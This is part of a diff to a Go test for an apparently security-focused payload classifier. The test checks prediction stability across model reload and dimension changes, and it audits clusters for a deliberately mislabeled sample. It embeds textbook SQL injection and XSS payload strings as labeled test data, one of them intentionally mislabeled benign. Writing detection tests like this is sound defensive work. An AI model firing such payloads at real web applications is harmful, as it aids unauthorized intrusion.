+		t.Errorf("v3 round-trip prediction drift: orig=%s(%.5f) vs reload=%s(%.5f)", pOrig.Label, pOrig.Confidence, pReload.Label, pReload.Confidence)
+	}
+	down64, err := reloaded.Downgrade(secvec.DimPVec)
+	if err != nil {
+		t.Fatalf("Downgrade(64d) v3: %v", err)
+	}
+	if p64 := down64.PredictFast(probeV.ToPVec()); !p64.IsAttack || p64.Label != secvec.ClassSQLi {
+		t.Errorf("Downgrade(64d) SQLi failed: got %s (conf=%.2f)", p64.Label, p64.Confidence)
+	}
+	up256, err := reloaded.Upgrade(secvec.DimPVec4x)
+	if err != nil {
+		t.Fatalf("Upgrade(256d) v3: %v", err)
+	}
+	if p256 := up256.PredictFast4x(probeV.Upgrade4x()); p256.Label != pOrig.Label || math.Abs(float64(p256.Confidence-pOrig.Confidence)) > 1e-3 {
+		t.Errorf("Upgrade(256d) drift: orig=%s(%.5f) vs up256=%s(%.5f)", pOrig.Label, pOrig.Confidence, p256.Label, p256.Confidence)
+	}
+
+	// 7. Exported AuditClusters2x unsupervised neighborhood & impostor discovery
+	auditPayloads := []struct {
+		label   string
+		payload string
+	}{
+		{secvec.ClassSQLi, "1' UNION SELECT 1,2,3 FROM users-- "},
+		{secvec.ClassSQLi, "admin' OR 1=1--"},
+		{secvec.ClassXSS, "<svg/onload=alert(1)>"},
+		{secvec.ClassBenignCrawlerBot, "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"},
+		{secvec.ClassBenignNaturalText, "<script>alert(1)</script>"}, // deliberate mislabel impostor!
+	}
+	vecs := make([]secvec.PVec2x, len(auditPayloads))
+	lbls := make([]string, len(auditPayloads))
+	for i, ap := range auditPayloads {
+		vecs[i] = secvec.EmbedPayload2xString(ap.payload)
+		lbls[i] = ap.label
+	}
+	rep := secvec.AuditClusters2x(vecs, lbls, pm, secvec.DefaultClusterAuditConfig())
+	if rep.TotalSamples != len(auditPayloads) || len(rep.CenterSummaries) != pm.TotalPrototypes() {
+		t.Errorf("AuditClusters2x summary mismatch: samples=%d centers=%d", rep.TotalSamples, len(rep.CenterSummaries))
+	}
+	if rep.TotalImpostors == 0 || len(rep.TopImpostors) == 0 {
+		t.Errorf("expected AuditClusters2x to detect deliberate mislabeled XSS-as-Benign impostor, got 0 impostors")
+	}
 }
